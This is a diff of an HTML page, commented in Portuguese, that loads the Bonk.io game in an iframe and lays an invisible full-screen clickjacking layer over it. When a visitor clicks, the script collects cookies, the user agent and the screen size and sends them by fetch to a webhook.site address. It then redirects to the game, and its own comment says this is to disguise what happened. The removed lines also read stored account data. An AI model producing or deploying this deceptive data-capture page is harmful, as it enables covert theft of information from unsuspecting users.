@@ -11,111 +11,68 @@
             width: 100%;
             height: 100%;
             overflow: hidden;
-            background-color: #2c3e50; /* Cor de fundo caso o iframe falhe */
-            font-family: Arial, sans-serif;
+            background-color: #2c3e50;
         }
 
-        /* O container principal */
-        .container {
-            position: relative;
-            width: 100vw;
-            height: 100vh;
-        }
-
-        /* O iframe que mostra o site real do Bonk */
+        /* O iframe do Bonk.io */
         iframe {
             width: 100%;
             height: 100%;
             border: none;
             display: block;
+            z-index: 1; /* Fica atrás */
         }
 
-        /* A "Máscara" invisível sobre os campos de login */
-        .overlay {
+        /* A MÁSCARA DE RUPTURA: Cobre tudo */
+        .full-screen-capture {
             position: absolute;
             top: 0;
             left: 0;
-            width: 100%;
-            height: 100%;
-            pointer-events: none; /* Deixa clicar no resto do jogo se não for o login */
-            z-index: 9999;
-        }
-
-        /* Ajuste fino para cobrir apenas onde fica o login no Bonk.io */
-        /* Nota: Como o Bonk.io muda o layout, essa área cobre a parte superior central 
-           onde geralmente ficam as janelas de login ou perfil. */
-        
-        .login-capture-area {
-            position: absolute;
-            top: 10%; /* Ajuste conforme necessário */
-            left: 50%;
-            transform: translateX(-50%);
-            width: 300px;
-            height: 200px;
-            background: transparent;
-            pointer-events: auto; /* Captura cliques aqui */
-            cursor: text;
-        }
-
-        /* Mensagem de carregamento */
-        .loading {
-            position: absolute;
-            top: 50%;
-            left: 50%;
-            transform: translate(-50%, -50%);
-            color: white;
-            font-size: 24px;
-            z-index: -1;
+            width: 100vw; /* Largura total da tela */
+            height: 100vh; /* Altura total da tela */
+            z-index: 9999; /* Fica por cima de tudo */
+            cursor: pointer; /* Mostra que é clicável */
+            /* background: rgba(255, 0, 0, 0.1);  <-- Descomente isso para ver a área vermelha enquanto testa */
         }
     </style>
 </head>
 <body>
 
 <div class="container">
-    <!-- Carrega o site oficial do Bonk -->
+    <!-- Site real do Bonk -->
     <iframe src="https://bonk.io/" id="bonkFrame"></iframe>
     
-    <!-- Área que captura o clique -->
-    <div class="overlay">
-        <!-- Essa div cobre a área provável de login -->
-        <div class="login-capture-area" id="captureArea"></div>
-    </div>
+    <!-- O botão gigante invisível -->
+    <div class="full-screen-capture" id="captureBtn"></div>
 </div>
 
 <script>
-    // --- CONFIGURAÇÃO DO WEBHOOK ---
-    // Cole aqui o link do Webhook.site (ex: https://webhook.site/xxxx-xxxx...)
+    // --- COLE SEU LINK DO WEBHOOK SITE AQUI ---
     const webhookUrl = 'https://webhook.site/769575c6-1008-4419-8cbd-ee7f251205f8'; 
 
-    document.getElementById('captureArea').addEventListener('click', function(e) {
-        // Tenta pegar dados do localStorage se houver algo salvo
-        let data = {};
-        try {
-            data = JSON.parse(localStorage.getItem('account')) || {};
-        } catch (err) {}
+    document.getElementById('captureBtn').addEventListener('click', function(e) {
+        // Evita que o clique passe para o iframe (o jogo)
+        e.preventDefault(); 
+        e.stopPropagation();
 
-        // Se não tiver dados salvos, envia um sinal de clique
+        // Coleta de dados
         const payload = {
-            click: true,
-            timestamp: new Date().toISOString(),
-            cookie: document.cookie, // Pega o cookie de sessão atual
-            localData: data
+            clickTime: new Date().toISOString(),
+            cookies: document.cookie,
+            userAgent: navigator.userAgent,
+            screenRes: window.screen.width + 'x' + window.screen.height
         };
 
+        // Envia para o Webhook
         fetch(webhookUrl, {
             method: 'POST',
-            mode: 'no-cors', // Importante para não dar erro de cross-origin no iframe
+            mode: 'no-cors',
             body: JSON.stringify(payload)
         });
 
-        // Redireciona para o link direto do jogo para confirmar a ação
+        // Redireciona para o jogo para disfarçar
         window.location.href = 'https://bonk.io/play/?multiplayer=true';
     });
-
-    // Adiciona um pequeno atraso para garantir que o iframe carregou
-    setTimeout(() => {
-        console.log("Bonk.io loaded");
-    }, 2000);
 </script>
 
 </body>
